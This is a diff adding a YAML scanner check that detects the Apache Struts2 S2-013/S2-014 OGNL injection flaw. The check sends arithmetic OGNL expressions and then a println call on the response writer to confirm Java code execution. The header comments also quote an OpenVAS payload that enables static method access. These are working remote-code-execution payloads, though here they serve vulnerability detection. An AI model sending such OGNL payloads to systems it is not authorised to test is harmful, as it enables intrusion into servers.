@@ -1,0 +1,208 @@
+# Apache Struts2 S2-013 / S2-014 (CVE-2013-1966, CVE-2013-2115) — OGNL
+# evaluation of request parameters through the includeParams attribute of the
+# <s:url> / <s:a> tags. Credit: active check ported from OpenVAS/Greenbone NASL
+# 2013/apache/gb_struts_s2-013_s2-014_active.nasl (GPL-2.0-only), then reworked.
+#
+# When a page renders <s:url includeParams="all|get"> (or <s:a>), Struts copies
+# every request parameter into the generated link and, before 2.3.14.2, runs
+# each value through OGNL translation: `%{...}` (S2-013) and `${...}` (S2-014,
+# the incomplete 2.3.14.1 fix) are evaluated and the result is written into
+# the href. Struts 2.3.14.2 stops evaluating and renders the raw value.
+#
+# The NASL POSTs `${#_memberAccess["allowStaticMethodAccess"]=true,
+# @java.lang.Thread@sleep(N000)}` to /struts2-blank/example/HelloWorld.action
+# (gated on ">Struts" + ">English<") and times 3 s and 5 s sleeps. Verified on
+# real struts2-blank 2.3.14 / 2.3.14.1 / 2.3.14.2 wars under Tomcat 9:
+#   - the stock blank app renders <s:url> with the default includeParams="none",
+#     so it is NOT vulnerable — the NASL's gate only identifies the app;
+#   - with includeParams="all", 2.3.14 evaluates both forms; 2.3.14.1 still
+#     evaluates arithmetic and instance-method calls but refuses static method
+#     access, so the NASL's Thread.sleep payload misses 2.3.14.1 (an S2-014
+#     false negative); 2.3.14.2 renders the raw percent-encoded value.
+#
+# This feed differs from the NASL (better detection, no timing):
+#   - parameters go in the QUERY STRING (GET): includeParams="get" only copies
+#     query parameters, so the NASL's POST body misses those pages;
+#   - stage 1 (QoD 75): `%{A*B}` and `${C*D}` with random operands and random
+#     parameter names; the computed product rendered after `<name>=` proves
+#     OGNL evaluation. A raw reflection can never contain the product;
+#   - stage 2 (QoD 97, only after stage 1): an instance-method call on the
+#     servlet response writer, println('NOCTIS'+(E*F)), in both `%{}` and `${}`
+#     forms — works on 2.3.14.1 too (no static method access needed). The
+#     marker is built by OGNL, so it never appears in the request. Nothing is
+#     written on the target; no OS command runs.
+#   - no crawler: loops over the NASL's struts2-blank URL, the same app
+#     deployed as ROOT, `/` and `/index.action`.
+uid: d822695d-78e3-411d-a8dd-cdc97d744283
+name: "Apache Struts2 S2-013 / S2-014 includeParams OGNL Remote Code Execution (CVE-2013-1966, CVE-2013-2115)"
+description: |
+  Apache Struts2 2.0.0 through 2.3.14.1 evaluates request parameters as OGNL
+  when a page renders an <s:url> or <s:a> tag with includeParams="all" or
+  "get" (S2-013, CVE-2013-1966; S2-014, CVE-2013-2115 for the incomplete
+  2.3.14.1 fix). This check sends GET requests to the struts2-blank
+  HelloWorld page and a few common Struts2 entry points with two randomly
+  named query parameters holding benign arithmetic in both `%{...}` and
+  `${...}` form, and reports when the computed product (never present in the
+  request) is rendered into the page's links. It then injects an OGNL call
+  that prints `NOCTIS<n>` on the servlet response writer, with <n> computed by
+  OGNL; that marker in the reply confirms unauthenticated Java code
+  execution. No OS command is run and nothing is written on the target.
+cves: [CVE-2013-1966, CVE-2013-2115]
+cvss: 8.1
+severity: high
+confidence_base: 0.30
+category: rce
+tags:
+  - apache
+  - struts
+  - ognl
+  - s2-013
+  - s2-014
+  - rce
+  - intrusive
+services:
+  - http
+  - https
+author: noctis
+version: "1.0.0"
+references:
+  - "https://nvd.nist.gov/vuln/detail/CVE-2013-1966"
+  - "https://nvd.nist.gov/vuln/detail/CVE-2013-2115"
+  - "https://cwiki.apache.org/confluence/display/WW/S2-013"
+  - "https://cwiki.apache.org/confluence/display/WW/S2-014"
+  - "OpenVAS/Greenbone NASL 2013/apache/gb_struts_s2-013_s2-014_active.nasl (GPL-2.0-only)"
+
+steps:
+  # ── Random parameter names and operands for this run ─────────────────────
+  - id: gen-operands
+    action: script
+    code: |
+      let a = rand_int(1013, 9973);
+      let b = rand_int(1013, 9973);
+      let c = rand_int(1013, 9973);
+      let d = rand_int(1013, 9973);
+      let e = rand_int(1013, 9973);
+      let f = rand_int(1013, 9973);
+      #{
+        p1: "n" + rand_str(8), p2: "n" + rand_str(8),
+        p3: "n" + rand_str(8), p4: "n" + rand_str(8),
+        a: a, b: b, c: c, d: d, e: e, f: f,
+        pct: a * b, dlr: c * d, marker: "NOCTIS" + (e * f)
+      }
+    store_as: og
+
+  # ── Every step below runs once per candidate URL (loop group). Pre-init the
+  # stored results: a failed request leaves store_as unset and the verify
+  # script would abort the whole test.
+  - id: init-arith-resp
+    action: set_var
+    var_name: arith_resp
+    var_value: {status: 0, body: null}
+    loop:
+      over:
+        - "/struts2-blank/example/HelloWorld.action"
+        - "/example/HelloWorld.action"
+        - "/index.action"
+        - "/"
+      var: s2013_path
+
+  - id: init-exec-resp
+    action: set_var
+    var_name: exec_resp
+    var_value: {status: 0, body: null}
+
+  - id: init-state
+    action: set_var
+    var_name: s2013
+    var_value: {pct: false, dlr: false, arith: false, exec: false}
+
+  # ── Stage 1: benign arithmetic, `%{}` (S2-013) and `${}` (S2-014) ────────
+  - id: ognl-arith
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{s2013_path}}?{{og.p1}}=%25%7B{{og.a}}*{{og.b}}%7D&{{og.p2}}=%24%7B{{og.c}}*{{og.d}}%7D"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: arith_resp
+
+  - id: verify-arith
+    action: script
+    code: |
+      let pct = false;
+      let dlr = false;
+      if type_of(arith_resp.body) == "string" {
+        pct = arith_resp.body.contains(og.p1 + "=" + og.pct);
+        dlr = arith_resp.body.contains(og.p2 + "=" + og.dlr);
+      }
+      #{ pct: pct, dlr: dlr, arith: pct || dlr, exec: false }
+    store_as: s2013
+
+  # ── Stage 2: println('NOCTIS'+(E*F)) on the response writer, both forms ──
+  # Decoded: %{#context['com.opensymphony.xwork2.dispatcher.HttpServletResponse']
+  #   .getWriter().println('NOCTIS'+(E*F))}  (and the same with ${...}).
+  - id: ognl-exec
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{s2013_path}}?{{og.p3}}=%25%7B%23context%5B%27com.opensymphony.xwork2.dispatcher.HttpServletResponse%27%5D.getWriter%28%29.println%28%27NOCTIS%27%2B%28{{og.e}}*{{og.f}}%29%29%7D&{{og.p4}}=%24%7B%23context%5B%27com.opensymphony.xwork2.dispatcher.HttpServletResponse%27%5D.getWriter%28%29.println%28%27NOCTIS%27%2B%28{{og.e}}*{{og.f}}%29%29%7D"
+    condition: "s2013.arith"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: exec_resp
+
+  - id: verify-exec
+    action: script
+    code: |
+      let exec = false;
+      if type_of(exec_resp.body) == "string" {
+        exec = exec_resp.body.contains(og.marker);
+      }
+      #{ pct: s2013.pct, dlr: s2013.dlr, arith: s2013.arith, exec: exec }
+    store_as: s2013
+
+  # ── Report: Java code execution confirmed (QoD 97) ───────────────────────
+  - id: report-exec
+    action: match
+    source: exec_resp.body
+    pattern: "NOCTIS[0-9]+"
+    condition: "s2013.exec"
+    on_match:
+      finding:
+        confidence_delta: 0.65
+        qod: 97
+        title: "Apache Struts2 S2-013 / S2-014 includeParams OGNL Remote Code Execution (CVE-2013-1966, CVE-2013-2115)"
+        description: >
+          {{s2013_path}} copies request parameters into a link rendered with
+          includeParams and evaluates them as OGNL. An injected expression
+          called println on the servlet response writer and printed
+          {{og.marker}}, a value computed by OGNL that was not in the request.
+          This confirms unauthenticated Java code execution (S2-013 / S2-014).
+          Upgrade Apache Struts to 2.3.14.2 or later.
+        evidence: "Java code execution — GET {{s2013_path}} with println('NOCTIS'+({{og.e}}*{{og.f}})) in %{} and ${} query parameters; reply contained {{og.marker}} (HTTP {{exec_resp.status}})"
+      stop: true
+
+  # ── Report: OGNL evaluation only (QoD 75) ────────────────────────────────
+  - id: report-arith
+    action: match
+    source: arith_resp.body
+    pattern: "n[a-z0-9]{8}=[0-9]+"
+    condition: "s2013.arith"
+    on_match:
+      finding:
+        confidence_delta: 0.45
+        qod: 75
+        title: "Apache Struts2 S2-013 / S2-014 includeParams OGNL Evaluation (CVE-2013-1966, CVE-2013-2115)"
+        description: >
+          {{s2013_path}} copies request parameters into a link rendered with
+          includeParams and evaluated a benign OGNL arithmetic expression,
+          rendering the computed product (`%{}` form evaluated: {{s2013.pct}},
+          `${}` form evaluated: {{s2013.dlr}}). The follow-up method-call
+          probe did not print its marker (blocked by a filter or a custom
+          configuration), so code execution was not confirmed, but OGNL
+          evaluation of request input is the S2-013 / S2-014 flaw. Upgrade
+          Apache Struts to 2.3.14.2 or later.
+        evidence: "OGNL evaluation — GET {{s2013_path}} with arithmetic {{og.a}}*{{og.b}} (%-form) and {{og.c}}*{{og.d}} ($-form); rendered {{og.p1}}={{og.pct}} ({{s2013.pct}}) / {{og.p2}}={{og.dlr}} ({{s2013.dlr}})"
+      stop: true
